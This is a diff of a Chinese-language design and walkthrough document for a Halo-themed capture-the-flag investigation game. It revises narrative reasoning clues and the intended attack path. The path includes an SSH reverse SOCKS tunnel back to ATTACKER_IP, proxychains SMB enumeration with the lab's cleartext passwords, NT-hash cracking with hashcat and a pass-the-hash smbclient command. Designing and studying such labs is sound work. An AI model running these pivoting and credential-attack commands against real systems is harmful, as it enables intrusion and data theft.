@@ -168,12 +168,12 @@ curl -c cookie.txt -X POST http://TARGET:8025/login --data "user=sysadmin&pass=s
 這是這一輪為了平衡「資安 vs 推理」比重新增的節點——Act I 原本純粹是技術性的 enumeration（找立足點、找密碼），沒有任何需要玩家自己下判斷的推理節點，跟 Act II（3.4 節）、Act III（4.4/4.5/4.5b 三個節點）的密度不成比例。這裡的推理不需要任何 Act II/III 才有的資料，純粹用 Act I 自己已經給的三組獨立線索：
 
 1. **搜尋結果的比例本身就是異常**：25 筆公開紀錄裡，剛好只有 LONGSHORE 給的這 3 筆是「Case Closed - Deceased (age 6)」，其他 22 筆是 Active 或平凡的結案——玩家如果多搜幾個名字，會自己注意到這 3 筆在統計上就是格格不入。
-2. **官方說法異常統一**：`welcome.txt`、`todo.txt`、webmail 的 "New Case Handler Onboarding" 這三個完全獨立的來源（給新人的口頭傳承、系統人員的私人待辦、Records 對全體 handler 的正式公告），對同一件事給出幾乎逐字相同的說法——「這只是 SPINDLE 遷移留下的假影，不用管」。T. Reyes 自己在私人信裡（"you're not going to believe this"）直接點出這個異常：他跟主管反映同一件事，得到的答案「跟複製貼上一樣，一字不改」——這句話本身就是在提示玩家「這個一致性不是巧合，是有人在統一口徑」。
+2. **官方說法異常統一**：`welcome.txt`、`todo.txt`、webmail 的 "New Case Handler Onboarding" 這三個完全獨立的來源（給新人的口頭傳承、系統人員的私人待辦、Records 對全體 handler 的正式公告），對同一件事的說法用詞不同、意思相同——「這只是 SPINDLE 遷移留下的東西，不用管」。真正逐字相同的是當面問到的回答：T. Reyes 私人信（"you're not going to believe this"）裡主管的答覆、N. Okafor 在除役工單串裡得到的答覆，都是「已知的遷移假影」；拿到 shell 之後，`reyes_scratch.txt` 還有三次一樣的紀錄。第二十八輪起文件不再點出這個一致性，要玩家自己對照。
 3. **這個「假影」剛好黏著 LONGSHORE 名單裡的其中兩個案子，而且黏了很多年**：兩封殖民地行政單位的公文（Dumont / Brandt）分別在詢問 Okafor 跟 Wren 的案子，兩邊都被 Records 用幾乎一樣的公式化語言打發，而且都明確提到「這不是第一次問了」「已經持續好幾年」。如果 SPINDLE 遷移的資料異常真的只是隨機的批次匯入雜訊，不會剛好是 LONGSHORE 名單裡的名字持續吸引外部單位跨年詢問——第三個名字（Farrow）這裡沒有對應的公文，玩家看到的是「三筆裡至少兩筆」這種不完美但仍然顯著的統計訊號，不是刻意湊好的三對三。
 
 玩家在這裡應該得出的結論，不是「官方在說謊」（那要到 Act II/III 才有實質證據），而是**「官方的說法太一致、太方便，一致到不像自然發生的」**——這是一個建立懷疑的節點，不是給答案的節點，跟後面 3.4/4.4/4.5/4.5b 節「證據互相矛盾、遊戲不告訴你誰對」的處理方式一致，不會提前劇透。（Dominic Farrow 這裡刻意不給對應的殖民地行政公文——三個名字裡留一個沒有這條支線，避免玩家覺得「每個名字都剛好有一封對應的信」太過工整，像是硬湊出來的規律。）
 
-**為什麼「純屬巧合」站不住腳，但「官方在說謊」也還站不住腳**：三個獨立來源（新人口頭傳承、系統人員私人待辦、Records 正式公告）如果真的各自獨立寫成，措辭不會近乎逐字相同——這是巧合說法的第一個破口。但即使措辭統一證明了「有人在統一口徑」，也還沒證明「統一的口徑是假的」：也可能真的就是一次批次匯入雜訊，只是剛好被寫進標準話術範本、大家照樣複製貼上，這種官僚惰性完全合理，不需要陰謀就能解釋統一措辭本身。真正讓「純屬雜訊」站不住腳的，是第 3 點的統計訊號（剛好黏著 LONGSHORE 名單裡的名字、剛好持續好幾年）——雜訊不會系統性地只黏著特定幾個名字。這正是這個節點停在「懷疑」而不是「結論」的原因：現有證據排除得掉「這是隨機雜訊」，但排除不掉「這是官僚惰性複製貼上，剛好蓋住了真正有問題的案子」與「這是刻意的統一說法」兩者之間的差別——這個差別要到 Act II/III 才有實質證據可以判斷。
+**為什麼「純屬巧合」站不住腳，但「官方在說謊」也還站不住腳**：Reyes 跟 Okafor 分屬不同單位，各自去問，得到的字句卻一模一樣——這是巧合說法的第一個破口。但即使措辭統一證明了「有人在統一口徑」，也還沒證明「統一的口徑是假的」：也可能真的就是一次批次匯入雜訊，只是剛好被寫進標準話術範本、大家照樣複製貼上，這種官僚惰性完全合理，不需要陰謀就能解釋統一措辭本身。真正讓「純屬雜訊」站不住腳的，是第 3 點的統計訊號（剛好黏著 LONGSHORE 名單裡的名字、剛好持續好幾年）——雜訊不會系統性地只黏著特定幾個名字。這正是這個節點停在「懷疑」而不是「結論」的原因：現有證據排除得掉「這是隨機雜訊」，但排除不掉「這是官僚惰性複製貼上，剛好蓋住了真正有問題的案子」與「這是刻意的統一說法」兩者之間的差別——這個差別要到 Act II/III 才有實質證據可以判斷。
 
 ### Act I 結論（玩家此時應該知道的）
 三筆名字是真的、系統裡有個叫 SPINDLE 的退役系統、有個叫 LEDGER 的內部系統、破出一組 webmail 密碼 `sysadmin/sierra117`、並從信箱拿到進 RELAY 的 SSH 密碼 `Ldgr-Duty#4471`；而且應該已經對「這只是遷移假影」這句官方說法產生懷疑——不是因為看到了矛盾的證據（那是 Act II 的事），而是因為這句話太一致、用得太剛好，剛好只蓋住這三個名字。**還不知道** ONI 涉入這起案件、不知道 Section III 這個內部單位，也不知道這起案件跟 SPARTAN-II 有什麼關係，更還沒有任何實質證據能反駁官方說法。
@@ -290,7 +290,7 @@ ssh -R 1080 <攻擊機自己的帳號>@ATTACKER_IP -N
 ```
 這樣攻擊機本機的 `127.0.0.1:1080` 就是一個 SOCKS 代理，背後走的是 relay 的網路視角（含 relay 能直連的 internal 網段）。接下來攻擊機自己的工具都透過 `proxychains4`（設定檔指向 `socks5 127.0.0.1 1080`）打：
 ```bash
-proxychains4 smbclient -L //cairn.internal/ -U sysadmin%microfilm -m NT1
+proxychains4 smbclient -L //cairn.internal/ -U sysadmin%microfilm
 proxychains4 curl http://cairn.internal:8080/
 ```
 （也可以用 relay 上的 socat 自己搭別的轉發方式，這是保留給玩家自己選工具的部分——重點是 archive 完全隔離在 internal network，任何方法都得先真正落地在 relay 的執行環境裡才能出得去。）
@@ -298,12 +298,12 @@ proxychains4 curl http://cairn.internal:8080/
 ### 4.2 SMB（445，`sysadmin` / `microfilm`——跟 webmail/SSH 都不同的第三組密碼）
 密碼來自 3.3 節 relay `service_accounts` 的 NT hash：`hashcat -m 1000 rockyou` 破出 `microfilm`，或不破直接 pass-the-hash。
 ```bash
-proxychains4 smbclient -L //cairn.internal/ -U sysadmin%microfilm -m NT1
-# 不破密碼直接 PtH（archive 的 NTLM/SMBv1 還開著）：
-proxychains4 smbclient -L //cairn.internal/ -U sysadmin --pw-nt-hash 094a00b344f30bd97254e4626887f893 -m NT1
+proxychains4 smbclient -L //cairn.internal/ -U sysadmin%microfilm
+# 不破密碼直接 PtH（hash 放在密碼的位置）：
+proxychains4 smbclient -L //cairn.internal/ -U 'sysadmin%094a00b344f30bd97254e4626887f893' --pw-nt-hash
 # public / confidential / backups
 ```
-`-m NT1` 是必要的（`smb.conf` 刻意 `server min protocol = NT1`）；若新版 smbclient 報 `NT_STATUS_INVALID_PARAMETER_MIX`，改用 `--option='client min protocol=NT1' --option='client max protocol=NT1'`，效果相同。
+不要加 `-m NT1`：archive 的 `smb.conf` 是 `server min protocol = NT1`，意思是**連** SMBv1 都收，但一樣收到 SMB3，預設參數就能連。新版 smbclient 加了 `-m NT1` 反而報 `NT_STATUS_INVALID_PARAMETER_MIX`（用戶端自己的最低版本是 SMB2）。真的要走 SMBv1，用 `--option='client min protocol=NT1' --option='client max protocol=NT1'`。
 
 **`public`**（guest 可讀寫，不需要密碼）：`welcome.txt`、`it_policy_reminder.txt`、`meeting_notes_disposition_q1.txt`、`records_retention_schedule.txt`、`regional_chat_export.txt`。後兩份是這輪新加的：
 - `records_retention_schedule.txt` — **帶線索，但要小心不要跟 root 文件的機制講反**。這份文件講兩件事：(1) 一般結案案件 30 年後會被標記進銷毀複審——Eli/Wren 這類 2517 年結案的案件，30 年後正好落在 2547 年，SPINDLE migration 前後那波「舊案件突然被重新翻出來」的行政活動有一部分就是這個常規複審造成的；(2) 但**disposition-hold 記錄（Farrow/07-B 那份低溫懸置單位）明文排除在常規複審排程之外**，只有在「持有系統本身被除役/遷移時」才會一併被拉出來做保管狀態複查——這句話才是真正對應 root 文件講的「SPINDLE 除役的標準檔案檢查把 07-B 列入審查清單」，不要讓玩家（或自己）誤以為是同一個 30 年排程機制觸發的，兩者是平行但不同的觸發路徑，只是剛好都落在 2547 年。
@@ -311,7 +311,7 @@ proxychains4 smbclient -L //cairn.internal/ -U sysadmin --pw-nt-hash 094a00b344f
 
 **`confidential`**（限定 `valid users = sysadmin`）：
 ```bash
-proxychains4 smbclient //cairn.internal/confidential -U sysadmin%microfilm -m NT1 \
+proxychains4 smbclient //cairn.internal/confidential -U sysadmin%microfilm \
   -c "get acquisition_directive_excerpt.txt; get acquisition_directive_scan.pdf; get disposition_order_2547-014.pdf; get legacy_service_credentials.txt; get cairn_backup_key; \
       get cairn_access_log_extract.txt; get petrov_i_performance_review_2518.txt; get spartan_designation_crosscheck.txt"
 ```
@@ -334,7 +334,7 @@ proxychains4 ssh -i cairn_backup_key sysadmin@cairn.internal
 
 **`backups`**（guest 可讀寫，操作失誤留下的東西）：
 ```bash
-proxychains4 smbclient //cairn.internal/backups -U sysadmin%microfilm -m NT1 \
+proxychains4 smbclient //cairn.internal/backups -U sysadmin%microfilm \
   -c "get casualty_log_partial.txt; get training_roster_fragment.txt; get old_budget_q3_2546.txt; \
       get dependent_notification_fragment.txt; get n.okafor_badge_photo.jpg; \
       get kade_m_separation_summary.txt; get castel_m_leave_record_2517.txt; get foia_review_2553.txt"
@@ -379,7 +379,7 @@ proxychains4 curl -b cairn_cookies.txt http://cairn.internal:8080/dashboard
 | # | 標題 | 內容重點 |
 |---|---|---|
 | 101 | ONI Section III - Disposition Order 2547-014 | 解釋 LEDGER/CAIRN 為什麼分兩層；Cmdr. Petrov 的正式授權；**註明這個節點只是待轉移的 staging mirror**，不是現役最高機密資料中心（解釋了為什麼這台機器資安這麼糟） |
-| 102 | Flash-Clone Substitution Protocol - Medical Annex | 掩蓋機制本身；Dr. Castel 自白「我事後審核簽核了三份」（她是計畫端醫療督導，不是到場簽署死亡證明的人——實際簽署人是各殖民地當地醫師） |
+| 102 | Substitution Protocol - Medical Annex | 掩蓋機制的規格表，不寫用途；Dr. Castel 手寫「我簽了其中三份」（她是計畫端醫療督導，不是到場簽署死亡證明的人——實際簽署人是各殖民地當地醫師） |
 | 103 | Correspondence Fragment - C. Halsey to Section III, 2517 | 道德複雜性，不是反派台詞 |
 | 104 | Internal Memo - CPO M. Kade to Records, 2540 | 訓練者的矛盾情感 + 追加的「07-B」線索（見 4.4） |
 | 105 | Medical Certification Log Fragment | 解答 102 的「三份 vs 四筆案件」落差 |
